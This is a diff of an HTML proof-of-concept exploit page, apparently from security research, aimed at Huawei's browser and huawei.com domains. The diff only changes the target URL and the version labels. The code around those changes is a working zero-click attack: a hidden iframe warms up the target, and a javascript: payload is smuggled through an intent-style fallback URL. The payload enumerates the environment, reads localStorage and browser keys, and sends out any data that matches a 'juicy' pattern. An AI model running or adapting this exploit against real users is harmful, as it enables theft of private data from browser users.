@@ -5,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>加载中…</title>
 <link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
-<link rel="prefetch" href="https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link">
+<link rel="prefetch" href="https://xiaoyi.huawei.com/">
 <style>
 body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
 #ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
@@ -13,10 +13,10 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.2 单页零click</div>
+<div id="ver">POC v4.3 单页零click</div>
 <div id="st">初始化…</div>
 <!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
-<iframe src="https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link" style="width:1px;height:1px;opacity:0.05"></iframe>
+<iframe src="https://xiaoyi.huawei.com/" style="width:1px;height:1px;opacity:0.05"></iframe>
 <p style="font-size:12px;color:#999">（若下方显示窗不足或自动触发失败，降级为手动单击下方链接）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
 
@@ -33,13 +33,13 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
  *   其余保持v4.0形态：轻量shell+iframe预热+auto-fire+同步click重试。
  * ===================================================================== */
 
-var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link';
+var TARGET = 'https://xiaoyi.huawei.com/';
 
 /* 胜出分支：feeds-drcn落地→环境枚举+invoke（AT/ST路径）+三通道exfil */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.2' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.3' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -79,7 +79,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.2] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.3] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -107,7 +107,7 @@ function WIN_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.2] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.3] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -177,12 +177,12 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  try { alert('[H-016 P3-WIN v4.2] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v4.3] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v4.2] ' + dump);
+      alert('[H-016 P3-RESULT v4.3] ' + dump);
     } catch (e) { }
   }, 1000);
 }
@@ -205,7 +205,7 @@ var go = document.getElementById('go');
 
 function rebuildHref() {
   try {
-    var js = "javascript:try{if(location.host.indexOf('feeds-drcn.cloud.huawei.com.cn')>-1){(" +
+    var js = "javascript:try{if(location.host.indexOf('huawei.com')>-1){(" +
       WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
     go.href = 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
       ';S.market_referrer=zzqx9k://warm;end';
